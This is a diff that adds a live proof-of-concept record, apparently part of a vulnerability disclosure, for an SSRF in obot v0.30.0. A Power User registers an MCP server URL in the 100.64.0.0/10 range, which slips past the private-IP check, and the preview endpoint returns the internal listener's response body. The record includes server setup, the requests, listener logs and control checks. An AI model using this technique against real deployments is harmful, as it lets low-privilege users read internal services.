@@ -1,0 +1,136 @@
+OBT-SSRF-02 — live v0.30.0 HTTP proof (Power User, response body returned)
+===========================================================================
+Captured 2026-12-22 (UTC). Target: obot-platform/obot tag v0.30.0,
+commit ca94829921ed04c79d2a3d4975111ec943802503, Go 1.27.5.
+All requests were made with the Power User’s own session cookie.
+
+Environment / build
+-------------------
+commit: ca94829921ed04c79d2a3d4975111ec943802503
+describe: v0.30.0
+go: go1.27.5 linux/amd64
+binary sha256: bdafe15d0c2475c89343784b416b5abd5096c9b980434a33879d279100879908  bin/obot
+source check: pkg/safehttp/ip.go:41-43 IsPrivate(ip) = anyIP(ip, net.IP.IsPrivate); no 100.64.0.0/10 check
+
+Server invocation (via pocs/live_cgnat_repro.sh):
+  OBOT_SERVER_ENABLE_AUTHENTICATION=true \
+  OBOT_SERVER_LOCAL_AUTH_INITIAL_OWNER_EMAIL=admin@live.test \
+  OBOT_SERVER_LOCAL_AUTH_INITIAL_OWNER_SETUP_TOKEN=... \
+  XDG_DATA_HOME=/tmp/obot-live-0300/data \
+  /tmp/obot-live-0300/bin/obot server --http-listen-port 18080 --disable-update-check
+
+Listener:
+  python3 /tmp/obot-live-0300/listener.py   # binds 100.64.0.1:18999
+  POST /mcp -> 401 {"error":"unauthorized"} without WWW-Authenticate
+  other -> 500 body "OBT-SSRF-02-LIVE-INTERNAL-BODY-9d4e7c2a"
+
+Command output
+--------------
+ca94829921ed04c79d2a3d4975111ec943802503
+go: downloading go1.27.5 (linux/amd64)
+go: downloading golang.org/x/term v0.48.0
+go: downloading golang.org/x/mod v0.42.0
+go: downloading github.com/klauspost/compress v1.20.5
+go: downloading github.com/golang-jwt/jwt/v5 v5.4.1-0.20261204065531-fbcecfe98dc2
+go: downloading github.com/obot-platform/mmmcp v0.2.3-0.20261211022130-5e49bc295bfb
+go: downloading golang.org/x/net v0.64.0
+go: downloading golang.org/x/crypto v0.60.0
+--- Power User identity ---
+{"id":"2","role":128,"effectiveRole":128,"groups":["power-user","basic","authenticated","api","llm","skills","mcp","device-scans"]}
+--- Power User workspaces ---
+{"items":[{"id":"puw1-2","created":"2026-12-22T20:40:44+01:00","type":"poweruserworkspace","userID":"2","role":128}]}
+--- create entry ---
+{"id":"puw1-2-cgnat-live-repro-9c959c3abwqm6","created":"2026-12-22T20:40:47+01:00","type":"mcpservercatalogentry","manifest":{"name":"cgnat-live-repro","shortDescription":"live proof","description":"","icon":"","runtime":"remote","remoteConfig":{"fixedURL":"http://100.64.0.1:18999/mcp"}},"editable":true}
+--- preview oauth-url (expect HTTP 400 containing OBT-SSRF-02-LIVE-INTERNAL-BODY-9d4e7c2a) ---
+HTTP/1.1 400 Bad Request
+Cache-Control: no-store, no-cache, must-revalidate, proxy-revalidate, max-age=0
+Content-Type: text/plain; charset=utf-8
+Expires: 0
+Pragma: no-cache
+Vary: Origin
+Vary: Accept-Language
+X-Content-Type-Options: nosniff
+X-Ratelimit-Limit: 200
+X-Ratelimit-Remaining: 196
+X-Ratelimit-Reset: Tue, 22 Dec 2026 19:40:48 UTC
+Date: Tue, 22 Dec 2026 19:40:47 GMT
+Content-Length: 320
+
+failed to check for MCP auth: failed to get client for server tool-preview-e8261ac7afb5f4b5: failed to connect MCP client: calling "initialize": sending "initialize": rejected by transport: failed to get protected resource metadata: metadata endpoint returned server error: 500 - OBT-SSRF-02-LIVE-INTERNAL-BODY-9d4e7c2a
+
+--- listener log ---
+[2026-12-22T19:40:47.644303+00:00] POST /mcp from 100.64.0.1
+  Host: 100.64.0.1:18999
+  User-Agent: Go-http-client/1.1
+  Content-Length: 276
+  Accept: application/json, text/event-stream
+  Content-Type: application/json
+  Mcp-Method: server/discover
+  Mcp-Protocol-Version: 2026-07-28
+  Accept-Encoding: gzip
+  BODY: {"jsonrpc":"2.0","id":1,"method":"server/discover","params":{"_meta":{"io.modelcontextprotocol/clientCapabilities":{},"io.modelcontextprotocol/clientInfo":{"name":"Obot MCP OAuth","title":"Obot MCP OAuth","version":""},"io.modelcontextprotocol/protocolVersion":"2026-07-28"}}}
+[2026-12-22T19:40:47.644873+00:00] GET /.well-known/oauth-protected-resource/mcp from 100.64.0.1
+  Host: 100.64.0.1:18999
+  User-Agent: Go-http-client/1.1
+  Accept: application/json
+  Accept-Encoding: gzip
+[2026-12-22T19:40:47.645570+00:00] POST /mcp from 100.64.0.1
+  Host: 100.64.0.1:18999
+  User-Agent: Go-http-client/1.1
+  Content-Length: 183
+  Accept: application/json, text/event-stream
+  Content-Type: application/json
+  Accept-Encoding: gzip
+  BODY: {"jsonrpc":"2.0","id":2,"method":"initialize","params":{"clientInfo":{"name":"Obot MCP OAuth","title":"Obot MCP OAuth","version":""},"protocolVersion":"2025-11-25","capabilities":{}}}
+[2026-12-22T19:40:47.645973+00:00] GET /.well-known/oauth-protected-resource/mcp from 100.64.0.1
+  Host: 100.64.0.1:18999
+  User-Agent: Go-http-client/1.1
+  Accept: application/json
+  Accept-Encoding: gzip
+--- control 127.0.0.1 ---
+failed to validate entry manifest: runtime remote validation error for field fixedURL: MCP server URL must not be a localhost URL: http://127.0.0.1:18999/mcp
+
+--- control 10.0.0.1 ---
+failed to validate entry manifest: runtime remote validation error for field fixedURL: MCP server URL must not resolve to a private IP address: http://10.0.0.1:18999/mcp
+
+
+Listener log
+------------
+[2026-12-22T19:40:47.644303+00:00] POST /mcp from 100.64.0.1
+  Host: 100.64.0.1:18999
+  User-Agent: Go-http-client/1.1
+  Content-Length: 276
+  Accept: application/json, text/event-stream
+  Content-Type: application/json
+  Mcp-Method: server/discover
+  Mcp-Protocol-Version: 2026-07-28
+  Accept-Encoding: gzip
+  BODY: {"jsonrpc":"2.0","id":1,"method":"server/discover","params":{"_meta":{"io.modelcontextprotocol/clientCapabilities":{},"io.modelcontextprotocol/clientInfo":{"name":"Obot MCP OAuth","title":"Obot MCP OAuth","version":""},"io.modelcontextprotocol/protocolVersion":"2026-07-28"}}}
+[2026-12-22T19:40:47.644873+00:00] GET /.well-known/oauth-protected-resource/mcp from 100.64.0.1
+  Host: 100.64.0.1:18999
+  User-Agent: Go-http-client/1.1
+  Accept: application/json
+  Accept-Encoding: gzip
+[2026-12-22T19:40:47.645570+00:00] POST /mcp from 100.64.0.1
+  Host: 100.64.0.1:18999
+  User-Agent: Go-http-client/1.1
+  Content-Length: 183
+  Accept: application/json, text/event-stream
+  Content-Type: application/json
+  Accept-Encoding: gzip
+  BODY: {"jsonrpc":"2.0","id":2,"method":"initialize","params":{"clientInfo":{"name":"Obot MCP OAuth","title":"Obot MCP OAuth","version":""},"protocolVersion":"2025-11-25","capabilities":{}}}
+[2026-12-22T19:40:47.645973+00:00] GET /.well-known/oauth-protected-resource/mcp from 100.64.0.1
+  Host: 100.64.0.1:18999
+  User-Agent: Go-http-client/1.1
+  Accept: application/json
+  Accept-Encoding: gzip
+
+Result
+------
+- v0.30.0 (latest release at test time) is still vulnerable.
+- Power User (role 128, groups power-user,basic,...; no admin/owner)
+  creates an editable workspace entry with fixedURL
+  http://100.64.0.1:18999/mcp.
+- POST .../generate-tool-previews/oauth-url?dryRun=true returns HTTP 400
+  containing the listener HTTP 500 body verbatim.
+- 127.0.0.1 and 10.0.0.1 are rejected at entry creation in the same run.
